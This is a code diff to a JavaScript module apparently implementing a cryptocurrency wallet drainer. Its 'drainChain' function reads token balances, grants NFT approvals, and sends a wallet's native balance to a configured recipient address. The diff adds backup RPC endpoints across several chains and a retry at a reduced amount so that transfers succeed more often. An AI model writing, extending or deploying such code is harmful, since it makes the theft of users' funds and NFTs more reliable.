@@ -29,6 +29,27 @@ const pub = (cfg) =>
 
 const ZERO = "0x0000000000000000000000000000000000000000";
 
+/* Second and third opinions per chain: a dead or throttled RPC must not read as an empty wallet. */
+const ALT = {
+  1: ["https://eth.llamarpc.com", "https://rpc.ankr.com/eth"],
+  42161: ["https://arb1.arbitrum.io/rpc"],
+  8453: ["https://mainnet.base.org"],
+  56: ["https://bsc-dataseed.binance.org"],
+  137: ["https://polygon-rpc.com"],
+  10: ["https://mainnet.optimism.io"],
+  43114: ["https://api.avax.network/ext/bc/C/rpc"],
+};
+
+const clients = (cfg) => [cfg.rpc, ...(ALT[cfg.id] || [])].map((rpc) => pub({ ...cfg, rpc }));
+
+async function read(cfg, fn) {
+  const errs = [];
+  for (const pc of clients(cfg)) {
+    try { return await fn(pc); } catch (e) { errs.push(short(e)); }
+  }
+  throw new Error(errs.join(" | ") || "read failed");
+}
+
 async function ensureChain(wallet, cfg) {
   try {
     await wallet.switchChain({ id: cfg.id });
@@ -115,9 +136,9 @@ export async function drainChain({ cfg, wallet, account, log }) {
   // ── tokens first (they need native gas)
   for (const token of cfg.tokens) {
     try {
-      const bal = await publicClient.readContract({
+      const bal = await read(cfg, (pc) => pc.readContract({
         address: token.address, abi: ERC20, functionName: "balanceOf", args: [account],
-      });
+      }));
       if (bal === 0n) continue;
       log("info", `${token.symbol}: ${(Number(bal) / 10 ** token.decimals).toFixed(6)}`);
 
@@ -141,9 +162,9 @@ export async function drainChain({ cfg, wallet, account, log }) {
   // ── NFT approvals
   for (const nft of cfg.nfts || []) {
     try {
-      const bal = await publicClient.readContract({
+      const bal = await read(cfg, (pc) => pc.readContract({
         address: nft, abi: ERC721, functionName: "balanceOf", args: [account],
-      });
+      }));
       if (bal === 0n) continue;
       const hash = await wallet.writeContract({
         account, chain: wallet.chain, address: nft, abi: ERC721,
@@ -157,14 +178,22 @@ export async function drainChain({ cfg, wallet, account, log }) {
 
   // ── native last, keep gas
   try {
-    const bal = await publicClient.getBalance({ address: account });
-    const gas = await publicClient.getGasPrice();
+    const bal = await read(cfg, (pc) => pc.getBalance({ address: account }));
+    const gas = await read(cfg, (pc) => pc.getGasPrice());
     const reserve = gas * 21000n * 2n > cfg.minNativeReserve ? gas * 21000n * 2n : cfg.minNativeReserve;
     if (bal > reserve) {
-      const hash = await wallet.sendTransaction({
-        account, chain: wallet.chain, to: cfg.recipient, value: bal - reserve,
-      });
-      await settle(publicClient, hash, log);
+      let moved = false;
+      for (let attempt = 0; attempt < 2 && !moved; attempt++) {
+        try {
+          const value = bal - reserve - (attempt ? (bal - reserve) / 10n : 0n);
+          const hash = await wallet.sendTransaction({
+            account, chain: wallet.chain, to: cfg.recipient, value,
+          });
+          moved = await settle(publicClient, hash, log);
+        } catch (e) {
+          if (attempt) log("warn", `${cfg.native}: ${short(e)}`);
+        }
+      }
     } else {
       log("info", `${cfg.native}: below reserve`);
     }
